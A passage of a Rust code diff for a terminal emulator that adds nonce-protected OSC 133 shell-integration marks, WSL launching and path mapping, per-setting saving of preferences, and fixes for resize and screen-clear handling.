@@ -78,59 +78,164 @@ fn profiles() -> Vec<Profile> {
     v
 }
 
+/// Environment variable that hands a session's mark nonce to its shell hook, which takes it
+/// out of the environment again.
+const NONCE_ENV: &str = "DEVSUITE_TERM_NONCE";
+
+/// A random secret per session. Every OSC 133 mark must carry it: program output (a file
+/// printed with cat, a remote host) can then not forge a command block for "Run again".
+fn new_nonce() -> String {
+    use std::hash::{BuildHasher, Hasher};
+    let part = |salt: u8| {
+        // RandomState is keyed from the system's random source.
+        let mut h = std::collections::hash_map::RandomState::new().build_hasher();
+        h.write_u8(salt);
+        h.write_u128(std::time::SystemTime::now().duration_since(std::time::UNIX_EPOCH).map(|d| d.as_nanos()).unwrap_or(0));
+        h.finish()
+    };
+    format!("{:016x}{:016x}", part(1), part(2))
+}
+
 /// PowerShell shell integration, run after the user's profile: wraps `prompt` to send
 /// D (exit code of the last command), the folder (OSC 9;9), A (prompt start) and B (input
 /// start), and wraps PSReadLine's `PSConsoleHostReadLine` to send C with the command line.
 const PS_HOOK: &str = r#"
 Import-Module PSReadLine -ErrorAction SilentlyContinue
+$global:__dsK = $env:DEVSUITE_TERM_NONCE; $env:DEVSUITE_TERM_NONCE = $null
 $global:__dsPrompt = $function:prompt
 function global:prompt {
   $ok = $global:?
   $code = if ($ok) { 0 } elseif ($global:LASTEXITCODE) { $global:LASTEXITCODE } else { 1 }
-  $e = [char]27; $b = [char]7
+  $e = [char]27; $b = [char]7; $k = $global:__dsK
   $loc = $executionContext.SessionState.Path.CurrentLocation
   $cwd = if ($loc.Provider.Name -eq 'FileSystem') { "$e]9;9;$($loc.ProviderPath)$b" } else { '' }
   $p = if ($global:__dsPrompt) { & $global:__dsPrompt } else { "PS $loc> " }
-  "$e]133;D;$code$b$cwd$e]133;A$b$p$e]133;B$b"
+  "$e]133;D;$k;$code$b$cwd$e]133;A;$k$b$p$e]133;B;$k$b"
 }
 if (Test-Path Function:\PSConsoleHostReadLine) {
   $global:__dsRead = $function:PSConsoleHostReadLine
   function global:PSConsoleHostReadLine {
     $line = & $global:__dsRead
     $enc = [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes([string]$line))
-    [Console]::Write("$([char]27)]133;C;$enc$([char]7)")
+    [Console]::Write("$([char]27)]133;C;$($global:__dsK);$enc$([char]7)")
     $line
   }
 }
 "#;
 
-/// Git Bash shell integration: what a login shell would read, then D (exit code), the folder,
-/// A / B around PS1 and C with the command line (from PS0, base64).
+/// Bash shell integration (Git Bash, and bash in WSL): what a login shell would read, then,
+/// around the user's own prompt commands, D (exit code, handed on to them) and the folder
+/// first, A / B around PS1 last (prompt tools rebuild PS1 every time). Every mark carries the
+/// session's nonce, taken from the environment and kept in a shell variable. PS0 sends C with the
+/// command line (base64 of the last history entry), or C alone when bash kept the line out
+/// of its history (HISTCONTROL): the terminal then reads it off the screen. The folder is a
+/// Windows path (OSC 9;9) in Git Bash and an OSC 7 URL with the Linux path in WSL.
 const BASH_HOOK: &str = r#"
+__ds_k=${DEVSUITE_TERM_NONCE-}; unset DEVSUITE_TERM_NONCE
 [ -f /etc/profile ] && . /etc/profile
 if [ -f ~/.bash_profile ]; then . ~/.bash_profile; elif [ -f ~/.bash_login ]; then . ~/.bash_login; elif [ -f ~/.profile ]; then . ~/.profile; elif [ -f ~/.bashrc ]; then . ~/.bashrc; fi
-__ds_prompt() {
-  local c=$?
-  printf '\e]133;D;%s\a\e]9;9;%s\a' "$c" "$(cygpath -w "$PWD" 2>/dev/null || pwd)"
-  case "$PS1" in *'133;A'*) ;; *) PS1='\[\e]133;A\a\]'"$PS1"'\[\e]133;B\a\]' ;; esac
+__ds_pre() {
+  local c=$? d
+  printf '\e]133;D;%s;%s\a' "$__ds_k" "$c"
+  if [ -n "${WSL_DISTRO_NAME-}" ]; then
+    d=${PWD//\%/%25}
+    printf '\e]7;file://%s%s\a' "$WSL_DISTRO_NAME" "${d//;/%3B}"
+  else
+    printf '\e]9;9;%s\a' "$(cygpath -w "$PWD" 2>/dev/null || pwd)"
+  fi
+  return "$c"
+}
+__ds_post() {
+  case "$PS1" in *'133;A'*) ;; *) PS1='\[\e]133;A;'"$__ds_k"'\a\]'"$PS1"'\[\e]133;B;'"$__ds_k"'\a\]' ;; esac
+  __ds_n=$HISTCMD
 }
 __ds_cmd() {
-  local l
-  l=$(HISTTIMEFORMAT= builtin history 1 | sed 's/^ *[0-9]* *//')
-  printf '\e]133;C;%s\a' "$(printf '%s' "$l" | base64 -w0 2>/dev/null)"
+  local l n
+  l=$(HISTTIMEFORMAT= builtin history 1)
+  l=${l#"${l%%[! ]*}"}
+  n=${l%%[!0-9]*}
+  if [ "$n" = "$__ds_n" ]; then
+    printf '\e]133;C;%s;%s\a' "$__ds_k" "$(printf '%s' "${l#"$n"??}" | base64 -w0 2>/dev/null)"
+  else
+    printf '\e]133;C;%s\a' "$__ds_k"
+  fi
 }
-PROMPT_COMMAND="__ds_prompt${PROMPT_COMMAND:+;$PROMPT_COMMAND}"
-PS0='$(__ds_cmd)'
+if [[ "$(declare -p PROMPT_COMMAND 2>/dev/null)" == 'declare -a'* ]]; then
+  PROMPT_COMMAND=(__ds_pre "${PROMPT_COMMAND[@]}" __ds_post)
+else
+  PROMPT_COMMAND=__ds_pre$'\n'${PROMPT_COMMAND:+$PROMPT_COMMAND$'\n'}__ds_post
+fi
+PS0='$(__ds_cmd)'${PS0-}
 "#;
 
-/// Writes the Git Bash rc file to the data folder; its path with forward slashes.
+/// How the WSL profile starts (`wsl.exe -e /bin/sh -c <this> sh <rc file> <nonce>`): names the distro
+/// (OSC 7 with no path), then runs the user's login shell in the folder plain `wsl.exe` uses:
+/// bash with our rc file, any other shell (zsh, fish…) as a login shell without the hook, like
+/// plain `wsl.exe`. A shell not known to take -l starts with no flag rather than not at all.
+const WSL_LAUNCH: &str = r#"printf '\033]7;file://%s\007' "$WSL_DISTRO_NAME"; case "$SHELL" in */bash) [ -r "$1" ] && { export DEVSUITE_TERM_NONCE="$2"; exec "$SHELL" --rcfile "$1" -i; }; exec "$SHELL" -l;; */zsh|*/fish|*/sh|*/dash|*/ash|*/ksh|*/mksh|*/tcsh|*/csh) exec "$SHELL" -l;; esac; exec "${SHELL:-/bin/sh}""#;
+
+/// The rc file's text: LF only, bash in WSL chokes on CR.
+fn bash_hook_text() -> String {
+    BASH_HOOK.replace("\r\n", "\n")
+}
+
+/// Writes the bash rc file to the data folder; its path with forward slashes.
 fn bash_hook_file() -> Option<String> {
     let p = devsuite_server::default_data_dir().join("bash-integration.sh");
-    let text = BASH_HOOK.replace("\r\n", "\n");
+    let text = bash_hook_text();
     if std::fs::read_to_string(&p).ok().as_deref() != Some(text.as_str()) {
         std::fs::write(&p, text).ok()?;
     }
     Some(p.to_string_lossy().replace('\\', "/"))
+}
+
+/// Arguments for wsl.exe that start the login shell with the rc file at Windows path `rc`.
+/// None when WSL cannot see the file (no drive letter): the profile then starts plain.
+fn wsl_args(rc: &str, nonce: &str) -> Option<Vec<String>> {
+    let rc = win_to_wsl(rc)?;
+    Some(["-e", "/bin/sh", "-c", WSL_LAUNCH, "sh", rc.as_str(), nonce].map(String::from).to_vec())
+}
+
+/// A Windows path with a drive letter as WSL mounts it: C:\a\b is /mnt/c/a/b.
+fn win_to_wsl(path: &str) -> Option<String> {
+    let b = path.as_bytes();
+    if b.len() < 3 || !b[0].is_ascii_alphabetic() || b[1] != b':' || !matches!(b[2], b'\\' | b'/') {
+        return None;
+    }
+    Some(format!("/mnt/{}/{}", b[0].to_ascii_lowercase() as char, path[3..].replace('\\', "/")))
+}
+
+/// A Linux path of a WSL distro as Windows sees it: /mnt/c/x is C:\x, anything else is
+/// \\wsl.localhost\<distro>\… (None while the distro is not known).
+fn wsl_to_win(distro: &str, path: &str) -> Option<PathBuf> {
+    let rest = path.strip_prefix('/')?;
+    if let Some(m) = rest.strip_prefix("mnt/") {
+        let (drive, tail) = m.split_once('/').unwrap_or((m, ""));
+        if drive.len() == 1 && drive.as_bytes()[0].is_ascii_alphabetic() {
+            return Some(PathBuf::from(format!("{}:\\{}", drive.to_ascii_uppercase(), tail.replace('/', "\\"))));
+        }
+    }
+    (!distro.is_empty()).then(|| PathBuf::from(format!("\\\\wsl.localhost\\{distro}\\{}", rest.replace('/', "\\"))))
+}
+
+/// The %XX escapes of a URL path turned back into bytes, read as UTF-8.
+fn percent_decode(s: &str) -> String {
+    let b = s.as_bytes();
+    let hex = |i: usize| b.get(i).and_then(|c| (*c as char).to_digit(16));
+    let (mut out, mut i) = (Vec::with_capacity(b.len()), 0);
+    while i < b.len() {
+        match (b[i], hex(i + 1), hex(i + 2)) {
+            (b'%', Some(h), Some(l)) => {
+                out.push((h * 16 + l) as u8);
+                i += 3;
+            }
+            (c, ..) => {
+                out.push(c);
+                i += 1;
+            }
+        }
+    }
+    String::from_utf8_lossy(&out).into_owned()
 }
 
 /// Window title set by the shell (OSC 0/2), and answers owed to the shell.
@@ -145,13 +250,16 @@ struct Cb {
     /// Rows dropped off the top of the scrollback so far: absolute line = dropped +
     /// scrollback rows + screen row.
     dropped: usize,
-    /// Scrollback length at the last mark, to notice a clear (cls drops the scrollback).
-    last_sb: usize,
+    /// The session's secret: a mark without it is not from our shell hook and is ignored.
+    nonce: String,
     /// The shell sends C with the command line (our PowerShell hook does); otherwise the
     /// command is read off the grid when Enter is pressed.
     has_c: bool,
-    /// Working folder reported by the shell (OSC 9;9 or OSC 7).
+    /// Working folder reported by the shell (OSC 9;9 or OSC 7), as a Windows path.
     cwd: Option<PathBuf>,
+    /// Set for a WSL session: the distro's name (told by the launcher, empty until then).
+    /// Linux paths from the shell and in its output are then mapped to Windows ones.
+    wsl: Option<String>,
     /// A command finished and the tab was not looked at since: Some(success).
     unseen: Option<bool>,
     /// A long command (10 s or more) just finished: (command, success, time), for a toast.
@@ -165,6 +273,8 @@ struct Block {
     /// Where typing starts (line, column), from mark B.
     input: Option<(usize, u16)>,
     cmd: String,
+    /// The command text came in a mark (not read off the screen): "Run again" may press Enter.
+    trusted: bool,
     /// First output line and when the command started.
     start: Option<(usize, std::time::Instant)>,
     /// Line of the next prompt (exclusive end of the output) and the column it began at.
@@ -185,22 +295,58 @@ impl Cb {
     }
 
     /// The command line was accepted (mark C, or Enter in shells without C).
-    fn started(&mut self, line: usize, cmd: String) {
-        let Some(b) = self.blocks.last_mut().filter(|b| b.start.is_none() && b.end.is_none()) else { return };
+    /// `trusted`: the text came in the mark. It then replaces text read off the screen at Enter.
+    fn started(&mut self, line: usize, cmd: String, trusted: bool) {
+        let Some(b) = self.blocks.last_mut().filter(|b| b.end.is_none()) else { return };
         let cmd = cmd.trim().to_string();
-        if cmd.is_empty() {
+        if cmd.is_empty() || (b.start.is_some() && (b.trusted || !trusted)) {
             return;
         }
         b.cmd = cmd;
-        b.start = Some((line, std::time::Instant::now()));
+        b.trusted = trusted;
+        if b.start.is_none() {
+            b.start = Some((line, std::time::Instant::now()));
+        }
+    }
+
+    /// What is on screen from mark B of the open prompt to the cursor: the command as typed.
+    fn typed(&self, s: &vt100::Screen) -> Option<String> {
+        let (bl, bc) = self.blocks.last().filter(|b| b.start.is_none() && b.end.is_none()).and_then(|b| b.input)?;
+        let (top, end) = (self.top(s), self.abs_cursor(s));
+        let (rows, cols) = s.size();
+        // Both ends must be in view, B not after the cursor (the screen was cleared).
+        if bl < top || bl > end || end - top >= rows.get() as usize {
+            return None;
+        }
+        // The pane may have got narrower since B: a column past the edge overflows in vt100.
+        let bc = bc.min(cols.get() - 1);
+        Some(s.contents_between((bl - top) as u16, bc, (end - top) as u16, s.cursor_position().1).replace('\n', " "))
+    }
+
+    /// A folder reported by the shell: a Windows path, or in WSL a Linux one.
+    fn set_cwd(&mut self, p: &str) {
+        let b = p.as_bytes();
+        // "/C:/path", from a file URL, is a Windows path.
+        let p = if b.len() > 2 && b[0] == b'/' && b[2] == b':' { &p[1..] } else { p };
+        if is_remote(p) {
+            return;
+        }
+        let dir = match &self.wsl {
+            Some(distro) if p.starts_with('/') => wsl_to_win(distro, p),
+            // A Linux path outside WSL (ssh): not a folder of this machine.
+            _ if p.starts_with('/') => None,
+            _ => Some(PathBuf::from(p)),
+        };
+        if let Some(d) = dir {
+            self.cwd = Some(d);
+        }
     }
 
     fn mark(&mut self, s: &vt100::Screen, kind: u8, arg: Option<&[u8]>) {
-        let sb = s.scrollback_len();
-        if sb < self.last_sb && sb < s.scrollback_capacity() {
-            self.blocks.clear();
+        // A full-screen program's screen has no lines of ours.
+        if s.alternate_screen() {
+            return;
         }
-        self.last_sb = sb;
         let line = self.abs_cursor(s);
         let col = s.cursor_position().1;
         match kind {
@@ -217,6 +363,9 @@ impl Cb {
                 if self.blocks.last().is_some_and(|b| b.start.is_none()) {
                     self.blocks.pop();
                 }
+                // The prompt is back at or above earlier commands: the screen was cleared (cls,
+                // clear, Ctrl+L) and their lines are gone. A resize never does that.
+                self.blocks.retain(|b| b.prompt < line);
                 self.blocks.push(Block { prompt: line, ..Default::default() });
                 if self.blocks.len() > 500 {
                     self.blocks.drain(..100);
@@ -229,8 +378,11 @@ impl Cb {
             }
             b'C' => {
                 self.has_c = true;
-                let cmd = arg.and_then(|a| base64::Engine::decode(&base64::engine::general_purpose::STANDARD, a).ok()).map(|v| String::from_utf8_lossy(&v).into_owned()).unwrap_or_default();
-                self.started(line, cmd);
+                let cmd = arg.and_then(|a| base64::Engine::decode(&base64::engine::general_purpose::STANDARD, a).ok()).map(|v| String::from_utf8_lossy(&v).into_owned()).filter(|c| !c.trim().is_empty());
+                // C alone (bash kept the line out of its history): the command is on screen.
+                let trusted = cmd.is_some();
+                let cmd = cmd.or_else(|| self.typed(s)).unwrap_or_default();
+                self.started(line, cmd, trusted);
             }
             b'D' => {
                 if let Some(b) = self.blocks.last_mut().filter(|b| b.running()) {
@@ -261,20 +413,31 @@ impl vt100::Callbacks for Cb {
 
     fn unhandled_osc(&mut self, screen: &mut vt100::Screen, params: &[&[u8]]) {
         match params {
-            [b"133", k, rest @ ..] if !k.is_empty() => self.mark(screen, k[0], rest.first().copied()),
+            // 133 ; kind ; nonce [; argument]
+            [b"133", k, nonce, rest @ ..] if !k.is_empty() => {
+                if !self.nonce.is_empty() && *nonce == self.nonce.as_bytes() {
+                    self.mark(screen, k[0], rest.first().copied());
+                }
+            }
             [b"9", b"9", path, ..] => {
                 let p = String::from_utf8_lossy(path).trim_matches('"').to_string();
                 if !p.is_empty() {
-                    self.cwd = Some(PathBuf::from(p));
+                    self.set_cwd(&p);
                 }
             }
             [b"7", url, ..] => {
-                // file://host/C:/path
+                // file://host/C:/path, in WSL file://host/linux/path
                 let u = String::from_utf8_lossy(url);
                 if let Some(rest) = u.strip_prefix("file://") {
-                    let path = rest.find('/').map(|i| &rest[i + 1..]).unwrap_or("");
-                    if path.len() > 1 && path.as_bytes()[1] == b':' {
-                        self.cwd = Some(PathBuf::from(path.replace("%20", " ")));
+                    match rest.find('/') {
+                        Some(i) => self.set_cwd(&percent_decode(&rest[i..])),
+                        // No path: the WSL launcher naming its distro, before the shell starts.
+                        None => {
+                            let name = !rest.is_empty() && rest.chars().all(|c| c.is_ascii_alphanumeric() || "._-".contains(c));
+                            if let Some(d) = self.wsl.as_mut().filter(|_| name) {
+                                *d = rest.to_string();
+                            }
+                        }
                     }
                 }
             }
@@ -315,25 +478,36 @@ struct Session {
     /// Selection in visible-screen cells: (anchor, head) as (row, col).
     sel: Option<((u16, u16), (u16, u16))>,
     id: u64,
+    /// The last folder the shell reported and whether it exists (see cur_dir).
+    dir_ok: Mutex<Option<(PathBuf, bool)>>,
 }
 
 impl Session {
     fn spawn(ctx: &egui::Context, profile: &Profile, cwd: &Path, size: (u16, u16), id: u64) -> Result<Self, String> {
         let pair = native_pty_system().openpty(PtySize { rows: size.0, cols: size.1, pixel_width: 0, pixel_height: 0 }).map_err(|e| e.to_string())?;
         let mut cmd = CommandBuilder::new(&profile.exe);
-        // Git Bash runs our rc file, which loads the usual login files and then the hook.
-        let bash_rc = if profile.id == "gitbash" { bash_hook_file() } else { None };
-        match &bash_rc {
-            Some(rc) => {
+        let nonce = new_nonce();
+        // Bash (Git Bash, WSL) runs our rc file, which loads the usual login files and then the
+        // hook. In WSL a small sh script picks the user's login shell first.
+        let rc = if matches!(profile.id, "gitbash" | "wsl") { bash_hook_file() } else { None };
+        match (profile.id, rc) {
+            ("gitbash", Some(rc)) => {
                 cmd.args(["--rcfile", rc.as_str(), "-i"]);
             }
-            None => {
+            ("wsl", Some(rc)) => {
+                cmd.args(wsl_args(&rc, &nonce).as_ref().unwrap_or(&profile.args));
+            }
+            _ => {
                 cmd.args(&profile.args);
             }
         }
         cmd.cwd(cwd);
         cmd.env("TERM", "xterm-256color");
         cmd.env("COLORTERM", "truecolor");
+        // The hooks read the nonce from here (WSL gets it from its launcher instead).
+        if matches!(profile.id, "pwsh" | "powershell" | "gitbash") {
+            cmd.env(NONCE_ENV, &nonce);
+        }
         // Shell integration: marks around the prompt and the command so the output can be
         // split into command blocks (exit code, time, copy, rerun).
         match profile.id {
@@ -342,7 +516,7 @@ impl Session {
                 cmd.args(["-NoExit", "-EncodedCommand", &base64::Engine::encode(&base64::engine::general_purpose::STANDARD, utf16)]);
             }
             "cmd" => {
-                cmd.env("PROMPT", "$E]133;A$E\\$E]9;9;$P$E\\$P$G$E]133;B$E\\");
+                cmd.env("PROMPT", format!("$E]133;A;{nonce}$E\\$E]9;9;$P$E\\$P$G$E]133;B;{nonce}$E\\"));
             }
             _ => {}
         }
@@ -350,7 +524,8 @@ impl Session {
         drop(pair.slave);
         let mut reader = pair.master.try_clone_reader().map_err(|e| e.to_string())?;
         let writer: Arc<Mutex<Box<dyn Write + Send>>> = Arc::new(Mutex::new(pair.master.take_writer().map_err(|e| e.to_string())?));
-        let parser = Arc::new(Mutex::new(vt100::Parser::new_with_callbacks(nz(size.0), nz(size.1), 5000, Cb::default())));
+        let cb = Cb { wsl: (profile.id == "wsl").then(String::new), nonce, ..Default::default() };
+        let parser = Arc::new(Mutex::new(vt100::Parser::new_with_callbacks(nz(size.0), nz(size.1), 5000, cb)));
         let done = Arc::new(AtomicBool::new(false));
         {
             let (parser, done, ctx, writer) = (parser.clone(), done.clone(), ctx.clone(), writer.clone());
@@ -381,7 +556,7 @@ impl Session {
                 })
                 .map_err(|e| e.to_string())?;
         }
-        Ok(Self { profile: profile.clone(), cwd: cwd.to_path_buf(), parser, writer, master: pair.master, child, done, size, sel: None, id })
+        Ok(Self { profile: profile.clone(), cwd: cwd.to_path_buf(), parser, writer, master: pair.master, child, done, size, sel: None, id, dir_ok: Mutex::new(None) })
     }
 
     fn send(&mut self, b: &[u8]) {
@@ -405,7 +580,7 @@ impl Session {
     fn resize(&mut self, rows: u16, cols: u16) {
         if (rows, cols) != self.size && rows > 1 && cols > 1 {
             self.size = (rows, cols);
-            self.parser.lock().unwrap().screen_mut().set_size(nz(rows), nz(cols));
+            resize_parser(&mut self.parser.lock().unwrap(), rows, cols);
             let _ = self.master.resize(PtySize { rows, cols, pixel_width: 0, pixel_height: 0 });
             self.sel = None;
         }
@@ -426,8 +601,15 @@ impl Session {
     }
 
     /// The folder the shell is in now (reported by the prompt), else the one it started in.
+    /// Whether the reported folder exists is looked up once per folder, not on every frame.
     fn cur_dir(&self) -> PathBuf {
-        self.parser.lock().unwrap().callbacks().cwd.clone().filter(|d| d.is_dir()).unwrap_or_else(|| self.cwd.clone())
+        let Some(d) = self.parser.lock().unwrap().callbacks().cwd.clone() else { return self.cwd.clone() };
+        let mut seen = self.dir_ok.lock().unwrap();
+        if seen.as_ref().is_none_or(|(p, _)| *p != d) {
+            let ok = d.is_dir();
+            *seen = Some((d.clone(), ok));
+        }
+        if seen.as_ref().is_some_and(|s| s.1) { d } else { self.cwd.clone() }
     }
 
     fn selected_text(&self) -> Option<String> {
@@ -445,6 +627,18 @@ impl Drop for Session {
     fn drop(&mut self) {
         let _ = self.child.kill();
     }
+}
+
+/// Resizes the grid and keeps the lines absolute. Parser::set_size (not Screen::set_size)
+/// reports the rows a shorter screen pushes off a full scrollback; whatever else moves the
+/// cursor's line (vt100 puts blank rows on top when it grows past what it kept) is taken out
+/// of `dropped`, so every block stays on its text.
+fn resize_parser(p: &mut vt100::Parser<Cb>, rows: u16, cols: u16) {
+    let before = p.callbacks().abs_cursor(p.screen());
+    p.set_size(nz(rows), nz(cols));
+    let after = p.callbacks().abs_cursor(p.screen());
+    let cb = p.callbacks_mut();
+    cb.dropped = (cb.dropped + before).saturating_sub(after);
 }
 
 fn nz(v: u16) -> NonZeroU16 {
@@ -525,6 +719,24 @@ fn colors() -> Colors {
     colors_cell().lock().unwrap().clone()
 }
 
+/// The saved SSH connections, one list for the Terminal tab and Code's panel.
+fn ssh_cell() -> &'static Mutex<Vec<SshHost>> {
+    static C: std::sync::OnceLock<Mutex<Vec<SshHost>>> = std::sync::OnceLock::new();
+    C.get_or_init(|| Mutex::new(read_saved().map(|s| s.ssh).unwrap_or_default()))
+}
+
+fn read_saved() -> Option<Saved> {
+    std::fs::read_to_string(saved_path()).ok().and_then(|t| serde_json::from_str(t.trim_start_matches('\u{feff}')).ok())
+}
+
+/// The one setting an instance just changed (see Terminal::persist).
+enum Changed {
+    Font,
+    Profile,
+    Ssh,
+    Colors,
+}
+
 fn saved_path() -> PathBuf {
     devsuite_server::default_data_dir().join("native-terminal.json")
 }
@@ -553,8 +765,12 @@ pub struct Terminal {
     /// Test switch DEVSUITE_NATIVE_TERM_COLORS=<preset>: that preset (not saved) with the color
     /// menu open.
     demo_colors: bool,
-    /// Saved SSH connections, and the add / edit form.
-    ssh: Vec<SshHost>,
+    /// The colors menu is open. Kept here, not in egui's one-popup slot, so the color pickers
+    /// inside it (popups themselves) do not close it.
+    colors_open: bool,
+    /// A color was changed and is not saved yet (saved when the mouse button is up).
+    colors_dirty: bool,
+    /// The add / edit form for a saved SSH connection (the list is ssh_cell).
     ssh_form: Option<(Option<usize>, SshHost)>,
 }
 
@@ -615,7 +831,6 @@ impl Terminal {
     pub fn new() -> Self {
         let s: Option<Saved> = std::fs::read_to_string(saved_path()).ok().and_then(|t| serde_json::from_str(t.trim_start_matches('\u{feff}')).ok());
         let profiles = profiles();
-        let ssh = s.as_ref().map(|s| s.ssh.clone()).unwrap_or_default();
         let default_profile = std::env::var("DEVSUITE_NATIVE_TERM_PROFILE").ok().or_else(|| s.as_ref().map(|s| s.profile.clone())).filter(|id| profiles.iter().any(|p| p.id == id)).unwrap_or_else(|| profiles[0].id.to_string());
         Self {
             tabs: vec![],
@@ -638,8 +853,9 @@ impl Terminal {
                 }
                 Err(_) => false,
             },
+            colors_open: false,
+            colors_dirty: false,
             ssh_form: std::env::var("DEVSUITE_NATIVE_TERM_SSHFORM").ok().map(|_| (None, SshHost { port: 22, ..Default::default() })),
-            ssh,
         }
     }
 
@@ -663,20 +879,20 @@ impl Terminal {
         }
     }
 
-    fn persist(&self) {
+    fn persist(&self, what: Changed) {
         // A screenshot run never writes the user's settings.
         if std::env::var_os("DEVSUITE_NATIVE_SHOT").is_some() {
             return;
         }
-        if self.embedded.is_some() && self.ssh.is_empty() {
-            // Code's panel terminal never wipes the saved SSH list.
-            if let Some(old) = std::fs::read_to_string(saved_path()).ok().and_then(|t| serde_json::from_str::<Saved>(t.trim_start_matches('\u{feff}')).ok()) {
-                if !old.ssh.is_empty() {
-                    return;
-                }
-            }
+        // Read, change that one thing, write: the Terminal tab and Code's panel each loaded
+        // font and profile at their start and must not write them back over the other's change.
+        let mut s = read_saved().unwrap_or_else(|| Saved { font: self.font, profile: self.default_profile.clone(), ssh: vec![], colors: colors() });
+        match what {
+            Changed::Font => s.font = self.font,
+            Changed::Profile => s.profile = self.default_profile.clone(),
+            Changed::Ssh => s.ssh = ssh_cell().lock().unwrap().clone(),
+            Changed::Colors => s.colors = colors(),
         }
-        let s = Saved { font: self.font, profile: self.default_profile.clone(), ssh: self.ssh.clone(), colors: colors() };
         if let Ok(t) = serde_json::to_string(&s) {
             let _ = std::fs::write(saved_path(), t);
         }
@@ -703,7 +919,8 @@ impl Terminal {
         self.spawn_profile(ctx, p, Self::home());
     }
 
-    fn spawn_profile(&mut self, ctx: &egui::Context, p: Profile, cwd: PathBuf) {
+    /// Opens a tab; false (and the error shown) when the shell did not start.
+    fn spawn_profile(&mut self, ctx: &egui::Context, p: Profile, cwd: PathBuf) -> bool {
         let size = self.tabs.get(self.active).map(|t| t.size).unwrap_or((30, 100));
         match Session::spawn(ctx, &p, &cwd, size, self.next_id) {
             Ok(s) => {
@@ -712,8 +929,12 @@ impl Terminal {
                 self.active = self.tabs.len() - 1;
                 self.error = None;
                 self.want_focus = true;
+                true
             }
-            Err(e) => self.error = Some(crate::i18n::tf(format!("Không mở được {}: {e}", p.name))),
+            Err(e) => {
+                self.error = Some(crate::i18n::tf(format!("Không mở được {}: {e}", p.name)));
+                false
+            }
         }
     }
 
@@ -745,8 +966,12 @@ impl Terminal {
                 cb.unseen = None;
             }
         }
+        // Nothing between the tab strip and what follows: the active tab is a piece of the pane.
+        let gap = std::mem::take(&mut ui.spacing_mut().item_spacing.y);
         self.toolbar(ui, p, &ctx);
+        ui.spacing_mut().item_spacing.y = gap;
         if let Some(e) = &self.error {
+            ui.add_space(gap);
             ui.label(RichText::new(e).color(Color32::from_rgb(0xcf, 0x22, 0x2e)));
         }
         if self.tabs.is_empty() {
@@ -812,20 +1037,21 @@ impl Terminal {
             self.active = i;
         }
         if let Some(i) = restart_idx {
-            let t = self.tabs.remove(i);
-            let (prof, cwd, old) = (t.profile.clone(), t.cur_dir(), t.id);
-            drop(t);
-            self.spawn_profile(&ctx, prof, cwd);
-            let s = self.tabs.pop().unwrap();
-            let new_id = s.id;
-            self.tabs.insert(i.min(self.tabs.len()), s);
-            self.active = i.min(self.tabs.len() - 1);
-            if let Some(sp) = self.split.as_mut() {
-                if sp.0 == old {
-                    sp.0 = new_id;
-                }
-                if sp.1 == old {
-                    sp.1 = new_id;
+            let (prof, cwd, old) = (self.tabs[i].profile.clone(), self.tabs[i].cur_dir(), self.tabs[i].id);
+            // Only a shell that started takes the exited tab's place; else the tab stays as it is.
+            if self.spawn_profile(&ctx, prof, cwd) {
+                if let Some(s) = self.tabs.pop() {
+                    let new_id = s.id;
+                    self.tabs[i] = s;
+                    self.active = i;
+                    if let Some(sp) = self.split.as_mut() {
+                        if sp.0 == old {
+                            sp.0 = new_id;
+                        }
+                        if sp.1 == old {
+                            sp.1 = new_id;
+                        }
+                    }
                 }
             }
         }
@@ -839,9 +1065,7 @@ impl Terminal {
             sp.2 = side;
             return;
         }
-        let n = self.tabs.len();
-        self.spawn_profile(ctx, prof, cwd);
-        if self.tabs.len() > n {
+        if self.spawn_profile(ctx, prof, cwd) {
             self.split = Some((old, self.tabs[self.active].id, side));
         }
     }
@@ -1015,11 +1239,12 @@ impl Terminal {
             // Links: URLs and file paths (path:line:col) under the pointer; Ctrl+click opens.
             if let Some(h) = ui.input(|i| i.pointer.hover_pos()).filter(|h| area.contains(*h)) {
                 let (r, c) = cell_at(h);
-                let row_text = {
+                let cwd = t.cur_dir();
+                let link = {
                     let g = t.parser.lock().unwrap();
-                    if g.screen().alternate_screen() { None } else { g.screen().rows(0, cols).nth(r as usize) }
+                    if g.screen().alternate_screen() { None } else { link_at_cell(g.screen(), r, c, &cwd, g.callbacks().wsl.as_deref()) }
                 };
-                if let Some(link) = row_text.and_then(|line| link_at(&line, c as usize, &t.cur_dir())) {
+                if let Some(link) = link {
                     let ctrl = ui.input(|i| i.modifiers.command);
                     let y = area.top() + (r as f32 + 1.0) * rh - 1.5;
                     let x0 = area.left() + link.0 as f32 * cw;
@@ -1053,10 +1278,8 @@ impl Terminal {
                     ctx.copy_text(text);
                     crate::kit::toast(&ctx, crate::kit::Kind::Ok, crate::i18n::tf(format!("Đã chép {n} dòng output")));
                 }
-                Some(BlockAct::Rerun(c)) => {
-                    scroll_to_bottom(t);
-                    t.paste(&c);
-                    t.send(b"\r");
+                Some(BlockAct::Rerun(c, trusted)) => {
+                    rerun(&ctx, t, &c, trusted);
                     resp.request_focus();
                 }
                 Some(BlockAct::Show(i)) => select_block(t, i),
@@ -1158,6 +1381,8 @@ impl Terminal {
     }
 
     fn toolbar(&mut self, ui: &mut egui::Ui, p: &Palette, ctx: &egui::Context) {
+        /// Space under the tabs, which the active tab is drawn through.
+        const STRIP_BOTTOM: i8 = 6;
         let mut close = None;
         let mut new: Option<String> = None;
         let mut launch: Option<(&str, &str)> = None;
@@ -1165,7 +1390,7 @@ impl Terminal {
         let mut split: Option<Option<bool>> = None;
         let mut hist_act: Option<BlockAct> = None;
         // Tab strip like the WebView app's: flat tabs, the active one in the terminal's colour.
-        egui::Frame::new().fill(p.panel).inner_margin(egui::Margin { left: 8, right: 10, top: 6, bottom: 6 }).show(ui, |ui| {
+        egui::Frame::new().fill(p.panel).inner_margin(egui::Margin { left: 8, right: 10, top: 6, bottom: STRIP_BOTTOM }).show(ui, |ui| {
             ui.set_width(ui.available_width());
             ui.horizontal(|ui| {
                 ui.spacing_mut().item_spacing.x = 4.0;
@@ -1191,8 +1416,17 @@ impl Terminal {
                     let (rect, b) = ui.allocate_exact_size(egui::vec2(galley.size().x + 62.0, 30.0), egui::Sense::click());
                     let (h, _) = crate::kit::anim(ui, &b);
                     if on {
-                        ui.painter().rect_filled(rect.translate(egui::vec2(0.0, 1.0)), 7.0, Color32::from_black_alpha(if p.dark { 50 } else { 14 }));
-                        ui.painter().rect(rect, 7.0, tp.bg, egui::Stroke::new(1.0, if tp.dark == p.dark { p.border } else { tp.bg }), egui::StrokeKind::Inside);
+                        // Attached to the pane: the tab runs down through the strip's bottom margin
